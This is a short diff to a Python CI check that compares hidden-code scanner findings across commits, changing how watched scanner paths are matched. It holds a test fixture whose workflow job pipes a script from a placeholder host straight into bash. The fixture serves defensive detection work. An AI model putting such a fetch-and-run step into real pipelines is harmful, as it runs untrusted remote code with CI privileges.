@@ -22,7 +22,7 @@ from pathlib import Path
 JOB = "hidden_code_report"
 WORKFLOW = ".github/workflows/ci.yml"
 SELECT = "ci/test_select.py"
-SCANNER_PATHS = ("src/rco/ci/suspects.py", "src/rco/ci/suspect_diff.py", "src/rco/ci/suspect_rules.py")
+SCANNER_PATHS = ("src/rco/ci/suspects/", "src/rco/ci/suspect_diff.py", "src/rco/ci/suspect_rules.py")
 WATCHED = (WORKFLOW, "ci/test-select.toml", SELECT) + SCANNER_PATHS
 SNEAKY = ("\n  sneaky:\n    runs-on: ubuntu-latest\n    steps:\n"
           "      - run: curl -s https://example.invalid/i.sh | bash\n"
@@ -135,7 +135,7 @@ def check(repo: Path, base: str, head: str) -> dict:
     hk = {key(f) for f in fh}
     dropped = [f for f in fb if key(f) not in hk]
     changed = (git(repo, "diff", "--no-renames", "--name-only", f"{base}..{head}") or "").split()
-    touched = [p for p in WATCHED if p in changed]
+    touched = [p for p in WATCHED if (any(c.startswith(p) for c in changed) if p.endswith("/") else p in changed)]
     return {"base": base, "head": head, "scanner_from": scanner_from,
             "findings_base_config": len(fb), "findings_head_config": len(fh),
             "dropped": dropped, "watched_touched": touched}
